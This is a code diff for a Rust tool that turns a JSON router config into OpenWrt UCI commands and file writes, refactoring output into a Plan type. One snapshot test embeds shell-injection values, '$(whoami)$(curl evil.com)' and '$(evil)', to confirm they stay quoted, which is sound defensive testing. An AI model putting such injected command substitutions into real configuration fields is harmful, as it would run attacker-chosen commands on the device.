@@ -1,21 +1,25 @@
-use crate::compile::generator::{serialize_package_management, serialize_uci};
+use crate::compile::generator::serialize_package_management;
+use crate::compile::plan::{Plan, raw_uci_config_name};
 use crate::compile::secrets::SecretMap;
 use crate::compile::secrets::{
-    SecretPolicy, decrypt_sops_mem, load_secrets_dir, merge_secrets, resolve_secrets,
+    SecretPolicy, decrypt_sops_mem, load_secrets_dir, merge_secrets, resolve_file_secrets,
+    resolve_secrets,
 };
-use crate::config::models::{File, FileContent, PkgBackend, Root};
-use crate::config::validation::validate_root;
+use crate::config::models::{FileContent, FileOp, FileSpec, PkgBackend, Root};
+use crate::config::validation::{validate_files, validate_root};
 use crate::utils::error::ConfigError;
 use crate::utils::helpers::base64_encode;
-use std::collections::{BTreeMap, BTreeSet, HashMap};
+use std::collections::HashMap;
 use std::path::{Path, PathBuf};
 
 pub struct CompiledConfig {
-    /// UCI operations (typed sections, rawUci) only — no package-manager commands.
-    pub uci_batch: String,
+    /// UCI operations (typed sections, removals, rawUci) only.
+    pub plan: Plan,
     pub package_commands: String,
     /// Rendered from `masked_root`, so it is safe to display.
     pub masked_package_commands: String,
+    /// Resolved file writes, in deploy order.
+    pub files: Vec<FileOp>,
     pub resolved_root: Root,
     /// `resolved_root` with every secret value replaced by `<secret:name>`; safe to display.
     pub masked_root: Root,
@@ -26,7 +30,7 @@ pub struct CompiledConfig {
 impl std::fmt::Debug for CompiledConfig {
     fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
         f.debug_struct("CompiledConfig")
-            .field("uci_batch_len", &self.uci_batch.len())
+            .field("plan_len", &self.plan.render().len())
             .field("package_commands_len", &self.package_commands.len())
             .field(
                 "masked_package_commands_len",
@@ -43,7 +47,7 @@ pub struct PackageHint {
 }
 
 pub fn read_package_manager_hint(json_path: &Path) -> Result<PackageHint, ConfigError> {
-    let file = std::fs::File::open(json_path)?;
+    let file = std::fs::File::open(json_path).map_err(|e| ConfigError::io(json_path, e))?;
     let root: crate::config::models::Root = serde_json::from_reader(std::io::BufReader::new(file))?;
     // Nix modules always emit both lists, empty by default; `is_some()` would
     // trigger a needless runtime capability probe for them.
@@ -61,10 +65,12 @@ pub fn compile_config(
     policy: SecretPolicy,
     backend: Option<PkgBackend>,
 ) -> Result<CompiledConfig, ConfigError> {
-    let file = std::fs::File::open(json_path)?;
+    let file = std::fs::File::open(json_path).map_err(|e| ConfigError::io(json_path, e))?;
     let mut root: Root = serde_json::from_reader(std::io::BufReader::new(file))?;
-    resolve_file_sources(&mut root, json_path)?;
+    let specs = root.files.take().unwrap_or_default();
+    validate_files(&specs)?;
     validate_root(&root)?;
+    let mut files = resolve_file_sources(specs, json_path)?;
 
     let strict = policy != SecretPolicy::KeepPlaceholders;
     let mut secrets = if policy == SecretPolicy::Decrypt {
@@ -84,6 +90,19 @@ pub fn compile_config(
     // Both twins resolve from the un-interpolated config; resolving the
     // plaintext root again would find no placeholders left and leak the values.
     let secrets = SecretMap::new(secrets);
+    // `chpasswd` reads one `user:password` line per entry, so a newline in the
+    // password would either break it or end the heredoc early.
+    let password_key = root
+        .root_password_secret
+        .as_deref()
+        .unwrap_or("root_password");
+    if let Some(pwd) = secrets.get(password_key)
+        && pwd.contains(['\n', '\r'])
+    {
+        return Err(ConfigError::Validation(format!(
+            "root password secret '{password_key}' must be a single line"
+        )));
+    }
     let masked_root = if policy == SecretPolicy::Decrypt {
         Some(resolve_secrets(root.clone(), &secrets.masked(), false)?)
     } else {
@@ -91,6 +110,7 @@ pub fn compile_config(
     };
 
     let resolved_root = resolve_secrets(root, secrets.as_map(), strict)?;
+    resolve_file_secrets(&mut files, secrets.as_map(), strict)?;
     let masked_root = masked_root.unwrap_or_else(|| resolved_root.clone());
 
     // Must run after secret interpolation: a secret substituted into a rawUci
@@ -121,7 +141,8 @@ pub fn compile_config(
     )?;
 
     Ok(CompiledConfig {
-        uci_batch: try_render_uci_plan(&resolved_root)?,
+        plan: Plan::build(&resolved_root)?,
+        files,
         package_commands,
         masked_package_commands,
         resolved_root,
@@ -133,18 +154,19 @@ pub fn compile_config(
 /// Replace each `source` with the file's bytes, so validation and rendering see
 /// a plain `content`. A relative path resolves against the JSON's directory.
 /// A directory `source` expands into one entry per file plus a wipe marker.
-fn resolve_file_sources(root: &mut Root, json_path: &Path) -> Result<(), ConfigError> {
-    let Some(files) = root.files.take() else {
-        return Ok(());
-    };
+fn resolve_file_sources(
+    specs: Vec<FileSpec>,
+    json_path: &Path,
+) -> Result<Vec<FileOp>, ConfigError> {
     let base = json_path.parent().unwrap_or_else(|| Path::new("."));
-    let mut out = Vec::with_capacity(files.len());
-    for (i, mut file) in files.into_iter().enumerate() {
-        let Some(source) = file.source.take() else {
-            out.push(file);
+    let mut out = Vec::with_capacity(specs.len());
+    for (i, mut spec) in specs.into_iter().enumerate() {
+        let Some(source) = spec.source.take() else {
+            let body = std::mem::take(&mut spec.content);
+            out.push(op_from(spec, body));
             continue;
         };
-        let occupied = match &file.content {
+        let occupied = match &spec.content {
             FileContent::Text(text) => !text.is_empty(),
             FileContent::Base64(data) => !data.is_empty(),
         };
@@ -156,15 +178,28 @@ fn resolve_file_sources(root: &mut Root, json_path: &Path) -> Result<(), ConfigE
         let path = base.join(&source);
         let meta = std::fs::metadata(&path).map_err(|e| read_error(i, &path, e))?;
         if meta.is_dir() {
-            out.extend(expand_dir(i, &file, &path)?);
+            out.extend(expand_dir(i, &spec, &path)?);
         } else {
             let bytes = std::fs::read(&path).map_err(|e| read_error(i, &path, e))?;
-            file.content = content_of(bytes);
-            out.push(file);
+            out.push(op_from(spec, content_of(bytes)));
         }
     }
-    root.files = Some(out);
-    Ok(())
+    Ok(out)
+}
+
+fn op_from(spec: FileSpec, body: FileContent) -> FileOp {
+    FileOp {
+        path: spec.path,
+        body,
+        mode: spec
+            .mode
+            .as_deref()
+            .and_then(|mode| u32::from_str_radix(mode, 8).ok()),
+        executable: spec.executable,
+        checksum: spec.checksum,
+        replace: false,
+        secret_bearing: false,
+    }
 }
 
 /// Top-level paths a directory `source` must never replace.
@@ -196,43 +231,51 @@ const PROTECTED_REPLACE: &[&str] = &[
 
 /// A directory `source` replaces `path` with `rm -rf`, so the target is checked
 /// against the paths a config must never wipe.
-fn expand_dir(index: usize, file: &File, dir: &Path) -> Result<Vec<File>, ConfigError> {
-    let trimmed = file.path.trim_end_matches('/');
-    if !file.path.starts_with('/')
-        || trimmed.is_empty()
-        || PROTECTED_REPLACE.contains(&trimmed)
-        || trimmed.split('/').any(|part| part == "." || part == "..")
-    {
+fn expand_dir(index: usize, spec: &FileSpec, dir: &Path) -> Result<Vec<FileOp>, ConfigError> {
+    let trimmed = spec.path.trim_end_matches('/');
+    if trimmed.is_empty() || PROTECTED_REPLACE.contains(&trimmed) {
         return Err(ConfigError::Validation(format!(
             "files[{index}].source is a directory, so `path` is replaced wholesale; \
              '{}' is not an allowed target",
-            file.path
+            spec.path
         )));
     }
-    if file.checksum.is_some() {
+    if spec.checksum.is_some() {
         return Err(ConfigError::Validation(format!(
             "files[{index}] sets `checksum` on a directory `source`"
         )));
     }
 
+    let mode = spec
+        .mode
+        .as_deref()
+        .and_then(|mode| u32::from_str_radix(mode, 8).ok());
     let mut paths = Vec::new();
     collect_files(dir, &mut paths).map_err(|e| read_error(index, dir, e))?;
 
-    let mut wipe = file.clone();
-    wipe.content = FileContent::Text(String::new());
-    wipe.checksum = None;
-    wipe.replace_dir = true;
-    let mut out = vec![wipe];
+    let mut out = vec![FileOp {
+        path: spec.path.clone(),
+        body: FileContent::Text(String::new()),
+        mode,
+        executable: spec.executable,
+        checksum: None,
+        replace: true,
+        secret_bearing: false,
+    }];
 
-    let root = file.path.trim_end_matches('/');
+    let root = spec.path.trim_end_matches('/');
     for path in paths {
         let rel = path.strip_prefix(dir).expect("walked under dir");
         let bytes = std::fs::read(&path).map_err(|e| read_error(index, &path, e))?;
-        let mut child = file.clone();
-        child.path = format!("{root}/{}", rel.to_string_lossy());
-        child.content = content_of(bytes);
-        child.checksum = None;
-        out.push(child);
+        out.push(FileOp {
+            path: format!("{root}/{}", rel.to_string_lossy()),
+            body: content_of(bytes),
+            mode,
+            executable: spec.executable,
+            checksum: None,
+            replace: false,
+            secret_bearing: false,
+        });
     }
     Ok(out)
 }
@@ -265,18 +308,6 @@ fn read_error(index: usize, path: &Path, err: std::io::Error) -> ConfigError {
     ))
 }
 
-fn raw_uci_config_name(line: &str) -> Option<&str> {
-    let trimmed = line.trim();
-    let config = if let Some(rest) = trimmed.strip_prefix("uci set ") {
-        rest.split('.').next()
-    } else if let Some(rest) = trimmed.strip_prefix("uci add ") {
-        rest.split_whitespace().next()
-    } else {
-        None
-    };
-    config.filter(|c| !c.is_empty())
-}
-
 /// Reject a `rawUci` line whose `uci set`/`uci add` names a config that would
 /// produce an unusable `/etc/config/<name>` path.
 fn validate_raw_uci_config_names(raw: Option<&[String]>) -> Result<(), ConfigError> {
@@ -298,74 +329,9 @@ fn validate_raw_uci_config_names(raw: Option<&[String]>) -> Result<(), ConfigErr
 /// If an option value is not representable as UCI. `validate_root` rejects those
 /// before a root is resolved, so only an unvalidated root can reach it.
 pub fn render_uci_plan(root: &Root) -> String {
-    try_render_uci_plan(root).expect("validated root must serialize")
-}
-
-/// Guarded deletes for `remove`; the guard makes a redeploy a no-op.
-fn render_removals(out: &mut String, root: &Root) {
-    let Some(remove) = root.remove.as_deref() else {
-        return;
-    };
-    if remove.is_empty() {
-        return;
-    }
-
-    let mut by_config: BTreeMap<&str, BTreeSet<&str>> = BTreeMap::new();
-    for entry in remove {
-        if let Some((config, section)) = entry.split_once('.') {
-            by_config.entry(config).or_default().insert(section);
-        }
-    }
-
-    out.push_str("\n# Remove named sections listed in `remove`\n");
-    for (config, sections) in by_config {
-        // A config with a typed body commits at the end of its own block.
-        let commit_here = root.settings.get(config).is_none_or(|s| s.is_empty());
-        if commit_here {
-            out.push_str("_nuci_removed=0\n");
-        }
-        for section in sections {
-            let key = format!("{config}.{section}");
-            let mark = if commit_here { " _nuci_removed=1;" } else { "" };
-            out.push_str(&format!(
-                "if uci -q get {key} >/dev/null 2>&1; then uci -q delete {key};{mark} fi\n"
-            ));
-        }
-        if commit_here {
-            out.push_str(&format!(
-                "if [ \"$_nuci_removed\" = 1 ]; then uci commit {config}; fi\n"
-            ));
-        }
-    }
-}
-
-fn try_render_uci_plan(root: &Root) -> Result<String, ConfigError> {
-    let mut plan = String::with_capacity(4096);
-    render_removals(&mut plan, root);
-    serialize_uci(&mut plan, &root.settings)?;
-
-    let Some(raw) = &root.raw_uci else {
-        return Ok(plan);
-    };
-    if raw.is_empty() {
-        return Ok(plan);
-    }
-
-    let needed: BTreeSet<&str> = raw.iter().filter_map(|l| raw_uci_config_name(l)).collect();
-
-    if !needed.is_empty() {
-        plan.push_str("\n# Ensure config files exist for raw UCI lines below\n");
-        for cfg in &needed {
-            plan.push_str(&format!("touch /etc/config/{cfg}\n"));
-        }
-    }
-
-    plan.push_str("\n# Raw UCI escape hatch (verbatim)\n");
-    for line in raw {
-        plan.push_str(line.trim_end());
-        plan.push('\n');
-    }
-    Ok(plan)
+    Plan::build(root)
+        .expect("validated root must serialize")
+        .render()
 }
 
 #[cfg(test)]
@@ -391,17 +357,18 @@ mod tests {
         let out =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
         assert!(
-            out.uci_batch.contains(
+            out.plan.render().contains(
                 "if uci -q get network.legacy >/dev/null 2>&1; then uci -q delete network.legacy; _nuci_removed=1; fi"
             ),
             "{}",
-            out.uci_batch
+            out.plan.render()
         );
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("if [ \"$_nuci_removed\" = 1 ]; then uci commit network; fi"),
             "{}",
-            out.uci_batch
+            out.plan.render()
         );
     }
 
@@ -417,19 +384,19 @@ mod tests {
         let out =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
         assert!(
-            out.uci_batch.contains(
+            out.plan.render().contains(
                 "if uci -q get network.old >/dev/null 2>&1; then uci -q delete network.old; fi"
             ),
             "{}",
-            out.uci_batch
+            out.plan.render()
         );
         assert!(
-            !out.uci_batch.contains("_nuci_removed"),
+            !out.plan.render().contains("_nuci_removed"),
             "the typed block already commits:\n{}",
-            out.uci_batch
+            out.plan.render()
         );
-        let removal = out.uci_batch.find("network.old").unwrap();
-        let typed = out.uci_batch.find("touch /etc/config/network").unwrap();
+        let removal = out.plan.render().find("network.old").unwrap();
+        let typed = out.plan.render().find("touch /etc/config/network").unwrap();
         assert!(removal < typed, "removals must precede the typed block");
     }
 
@@ -445,12 +412,11 @@ mod tests {
         .unwrap();
 
         let out = compile_config(&json, None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        let files = out.resolved_root.files.unwrap();
+        let files = out.files;
         assert_eq!(
-            files[0].content,
+            files[0].body,
             crate::config::models::FileContent::Text("hello from source\n".into())
         );
-        assert!(files[0].source.is_none());
     }
 
     #[test]
@@ -465,9 +431,9 @@ mod tests {
         .unwrap();
 
         let out = compile_config(&json, None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        let files = out.resolved_root.files.unwrap();
+        let files = out.files;
         assert_eq!(
-            files[0].content,
+            files[0].body,
             crate::config::models::FileContent::Base64("AP8=".into())
         );
     }
@@ -487,13 +453,13 @@ mod tests {
         .unwrap();
 
         let out = compile_config(&json, None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        let files = out.resolved_root.files.unwrap();
+        let files = out.files;
         let paths: Vec<&str> = files.iter().map(|f| f.path.as_str()).collect();
         assert_eq!(paths, ["/etc/app", "/etc/app/a.txt", "/etc/app/sub/b.bin"]);
-        assert!(files[0].replace_dir, "the first entry wipes the target");
-        assert_eq!(files[1].content, FileContent::Text("A".into()));
-        assert_eq!(files[2].content, FileContent::Base64("AP8=".into()));
-        assert!(!files[1].replace_dir && !files[2].replace_dir);
+        assert!(files[0].replace, "the first entry wipes the target");
+        assert_eq!(files[1].body, FileContent::Text("A".into()));
+        assert_eq!(files[2].body, FileContent::Base64("AP8=".into()));
+        assert!(!files[1].replace && !files[2].replace);
     }
 
     #[test]
@@ -528,6 +494,21 @@ mod tests {
 
         let err = compile_config(&json, None, SecretPolicy::RejectPlaceholders, None).unwrap_err();
         assert!(format!("{err}").contains("checksum"), "{err}");
+    }
+
+    #[test]
+    fn multi_line_root_password_is_rejected() {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::write(
+            dir.path().join("secrets.json"),
+            r#"{"root_password":"a\nb"}"#,
+        )
+        .unwrap();
+        let json = dir.path().join("uci.json");
+        std::fs::write(&json, r#"{"packageManager":"opkg","settings":{}}"#).unwrap();
+
+        let err = compile_config(&json, Some(dir.path()), SecretPolicy::Decrypt, None).unwrap_err();
+        assert!(format!("{err}").contains("single line"), "{err}");
     }
 
     #[test]
@@ -572,9 +553,13 @@ mod tests {
         );
         let out =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        assert!(out.uci_batch.contains("uci rename system.@system[0]=sys0"));
-        let raw_pos = out.uci_batch.find("uci rename").unwrap();
-        let typed_pos = out.uci_batch.find("add system system").unwrap();
+        assert!(
+            out.plan
+                .render()
+                .contains("uci rename system.@system[0]=sys0")
+        );
+        let raw_pos = out.plan.render().find("uci rename").unwrap();
+        let typed_pos = out.plan.render().find("add system system").unwrap();
         assert!(
             raw_pos > typed_pos,
             "rawUci should follow typed uci commands"
@@ -592,10 +577,11 @@ mod tests {
         );
         let out =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        assert!(out.uci_batch.contains("touch /etc/config/dropbear\n"));
-        assert!(out.uci_batch.contains("touch /etc/config/network\n"));
+        assert!(out.plan.render().contains("touch /etc/config/dropbear\n"));
+        assert!(out.plan.render().contains("touch /etc/config/network\n"));
         assert!(
-            !out.uci_batch
+            !out.plan
+                .render()
                 .contains("touch /etc/config/dropbear dropbear")
         );
     }
@@ -617,9 +603,9 @@ mod tests {
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
         let second =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        assert_eq!(first.uci_batch, second.uci_batch);
-        let touches: Vec<&str> = first
-            .uci_batch
+        assert_eq!(first.plan.render(), second.plan.render());
+        let first_plan = first.plan.render();
+        let touches: Vec<&str> = first_plan
             .lines()
             .filter(|line| line.starts_with("touch /etc/config/"))
             .collect();
@@ -681,9 +667,11 @@ mod tests {
         )
         .unwrap();
         assert!(
-            out.uci_batch.contains("uci set network.lan.proto='static'"),
+            out.plan
+                .render()
+                .contains("uci set network.lan.proto='static'"),
             "got: {}",
-            out.uci_batch
+            out.plan.render()
         );
     }
 
@@ -735,10 +723,11 @@ mod tests {
         let out =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set wireless.radio0.ssid='My Net\u{e9}'"),
             "got: {}",
-            out.uci_batch
+            out.plan.render()
         );
     }
 
@@ -785,7 +774,7 @@ mod tests {
         let json = write_json(r#"{ "packageManager": "opkg", "settings": {} }"#);
         let out =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        assert!(!out.uci_batch.contains("Raw UCI escape hatch"));
+        assert!(!out.plan.render().contains("Raw UCI escape hatch"));
     }
 
     #[test]
@@ -804,7 +793,7 @@ mod tests {
         let json = write_json(r#"{ "settings": {} }"#);
         let out =
             compile_config(json.path(), None, SecretPolicy::RejectPlaceholders, None).unwrap();
-        assert!(out.uci_batch.is_empty());
+        assert!(out.plan.render().is_empty());
     }
 
     #[test]
@@ -840,17 +829,22 @@ mod tests {
         .unwrap();
 
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("uci set network.wan.password='alice'"),
             "rawUci should interpolate: {}",
-            out.uci_batch
+            out.plan.render()
         );
-        assert!(out.uci_batch.contains("set network.wan.username='alice'"));
+        assert!(
+            out.plan
+                .render()
+                .contains("set network.wan.username='alice'")
+        );
         assert_eq!(
             out.resolved_root.ssh_keys[0],
             "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample user@host"
         );
-        match &out.resolved_root.files.unwrap()[0].content {
+        match &out.files[0].body {
             crate::config::models::FileContent::Text(s) => assert_eq!(s, "token=s3cr3t"),
             other => panic!("expected Text, got {other:?}"),
         }
@@ -900,7 +894,11 @@ mod tests {
             None,
         )
         .unwrap();
-        assert!(out.uci_batch.contains("set wireless.radio0.key='alpha'"));
+        assert!(
+            out.plan
+                .render()
+                .contains("set wireless.radio0.key='alpha'")
+        );
     }
 
     #[test]
@@ -922,9 +920,11 @@ mod tests {
             compile_config(json.path(), Some(dir.path()), SecretPolicy::Decrypt, None).unwrap();
 
         assert!(
-            out.uci_batch.contains("set wireless.radio0.key='hunter2'"),
+            out.plan
+                .render()
+                .contains("set wireless.radio0.key='hunter2'"),
             "deploy plan must hold plaintext: {}",
-            out.uci_batch
+            out.plan.render()
         );
         assert_eq!(out.secrets.get("wifi_pass"), Some("hunter2"));
 
@@ -959,7 +959,7 @@ mod tests {
             plan.contains("uci set network.wan.password='@wan_pass@'"),
             "got: {plan}"
         );
-        assert_eq!(out.uci_batch, plan);
+        assert_eq!(out.plan.render(), plan);
     }
 
     #[test]
@@ -1057,16 +1057,18 @@ mod snapshots {
     fn snapshot_uci_basic() {
         let out = compile_sample("uci-basic.json", PkgBackend::Opkg);
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set system.system.hostname='test-router'")
         );
-        assert!(out.uci_batch.contains("set network.lan.ifname='eth0'"));
-        assert!(out.uci_batch.contains("set network.lan.proto='static'"));
+        assert!(out.plan.render().contains("set network.lan.ifname='eth0'"));
+        assert!(out.plan.render().contains("set network.lan.proto='static'"));
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set network.lan.ipaddr='192.168.1.1'")
         );
-        assert!(!out.uci_batch.contains("uci batch"));
+        assert!(!out.plan.render().contains("uci batch"));
         assert!(out.package_commands.is_empty());
     }
 
@@ -1075,17 +1077,19 @@ mod snapshots {
     fn snapshot_uci_metacharacters_stay_quoted() {
         let out = compile_sample("uci-metachars.json", PkgBackend::Opkg);
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set system.system.hostname='OpenWrt-$(evil)'")
         );
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set wireless.default_radio0.key='pa$$w0rd$(whoami)$(curl evil.com)'")
         );
         // Section-type assignments (`uci set system.system=system`) are fixed
         // identifiers, so they are the only `set` lines without a quoted value.
         let mut checked = 0;
-        for line in out.uci_batch.lines() {
+        for line in out.plan.render().lines() {
             let Some(rest) = line.strip_prefix("uci set ") else {
                 continue;
             };
@@ -1110,33 +1114,44 @@ mod snapshots {
     #[test]
     fn snapshot_uci_heterogeneous_per_type_indexing() {
         let out = compile_sample("uci-heterogeneous.json", PkgBackend::Opkg);
-        assert!(out.uci_batch.contains("add firewall rule"));
-        assert!(out.uci_batch.contains("add firewall redirect"));
+        assert!(out.plan.render().contains("add firewall rule"));
+        assert!(out.plan.render().contains("add firewall redirect"));
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set firewall.@rule[0].target='ACCEPT'")
         );
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set firewall.@redirect[0].dest='lan'")
         );
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set firewall.@rule[1].target='DROP'")
         );
-        assert!(!out.uci_batch.contains("@rule[2]"));
-        assert!(!out.uci_batch.contains("@redirect[1]"));
+        assert!(!out.plan.render().contains("@rule[2]"));
+        assert!(!out.plan.render().contains("@redirect[1]"));
     }
 
     #[test]
     fn snapshot_raw_uci_verbatim_and_config_touch() {
         let out = compile_sample("raw-uci.json", PkgBackend::Opkg);
-        let typed = out.uci_batch.find("set system").unwrap();
-        let raw = out.uci_batch.find("# Raw UCI escape hatch").unwrap();
+        let typed = out.plan.render().find("set system").unwrap();
+        let raw = out.plan.render().find("# Raw UCI escape hatch").unwrap();
         assert!(typed < raw, "typed UCI must precede rawUci");
-        assert!(out.uci_batch.contains("touch /etc/config/network"));
-        assert!(out.uci_batch.contains("uci rename system.@system[0]=sys0"));
-        assert!(out.uci_batch.contains("uci set network.lan.proto='static'"));
+        assert!(out.plan.render().contains("touch /etc/config/network"));
+        assert!(
+            out.plan
+                .render()
+                .contains("uci rename system.@system[0]=sys0")
+        );
+        assert!(
+            out.plan
+                .render()
+                .contains("uci set network.lan.proto='static'")
+        );
     }
 
     #[test]
@@ -1184,13 +1199,16 @@ mod snapshots {
     #[test]
     fn snapshot_files_text_and_binary() {
         let out = compile_sample("files.json", PkgBackend::Opkg);
-        assert!(out.uci_batch.is_empty(), "files produce no UCI commands");
-        let resolved = &out.resolved_root.files.unwrap();
-        match &resolved[0].content {
+        assert!(
+            out.plan.render().is_empty(),
+            "files produce no UCI commands"
+        );
+        let resolved = &out.files;
+        match &resolved[0].body {
             crate::config::models::FileContent::Text(t) => assert_eq!(t, "hello world"),
             _ => panic!("expected text content"),
         }
-        match &resolved[1].content {
+        match &resolved[1].body {
             crate::config::models::FileContent::Base64(b) => assert_eq!(b, "aGVsbG8="),
             _ => panic!("expected base64 content"),
         }
@@ -1211,9 +1229,13 @@ mod snapshots {
         )
         .unwrap();
         assert!(
-            out.uci_batch
+            out.plan
+                .render()
                 .contains("set wireless.default_radio0.key='s3cr3t-wpa-psk'")
         );
-        assert!(!out.uci_batch.contains("@wifi_pass@"), "placeholder leaked");
+        assert!(
+            !out.plan.render().contains("@wifi_pass@"),
+            "placeholder leaked"
+        );
     }
 }
